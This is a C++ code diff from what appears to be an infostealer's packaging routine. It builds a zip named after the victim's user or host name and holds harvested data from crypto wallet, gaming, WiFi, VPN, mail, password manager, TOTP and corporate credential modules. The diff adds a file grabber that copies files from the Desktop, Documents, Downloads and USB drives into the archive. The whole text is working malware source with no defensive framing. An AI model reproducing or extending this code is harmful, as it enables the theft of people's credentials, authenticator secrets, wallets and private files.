@@ -179,7 +179,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
                      const ExodusOut& exo, const GamingOut& gm,
                      const WifiOut& wifi, const VpnOut& vpn,
                      const MailOut& mail, const PassmanOut& pm,
-                     const TotpOut& totp, const CorpOut& corp) {
+                     const TotpOut& totp, const CorpOut& corp, const FileGrabOut& fg) {
     Package p;
     std::string user = SafeName(sys.user.empty() ? sys.host : sys.user);
     p.zipName = "[" + user + "].zip";
@@ -402,6 +402,20 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         z.Add("Corp/Summary.txt", "credman=" + std::to_string(corp.ncreds) +
                                   " accounts=" + std::to_string(corp.naccounts) +
                                   " files=" + std::to_string(corp.nfiles) + "\n");
+    }
+    // ---- Files: Desktop/Documents/Downloads/USB ----
+    {
+        std::string names;
+        for (auto& nm : fg.names) names += nm + "\n";
+        for (auto& f : fg.files) {
+            std::string zn = f.rel;
+            for (auto& ch : zn) if (ch == '\\') ch = '/';
+            if (zn.rfind("Files/", 0) != 0) zn = "Files/" + zn;
+            z.Add(zn, f.data.data(), f.data.size());
+        }
+        z.Add("Files/List.txt", names.empty() ? "No interesting files found.\n" : names);
+        z.Add("Files/Summary.txt", "files=" + std::to_string(fg.nfiles) +
+                                   " bytes=" + std::to_string(fg.nbytes) + "\n");
     }
 
     p.data = z.Finish();
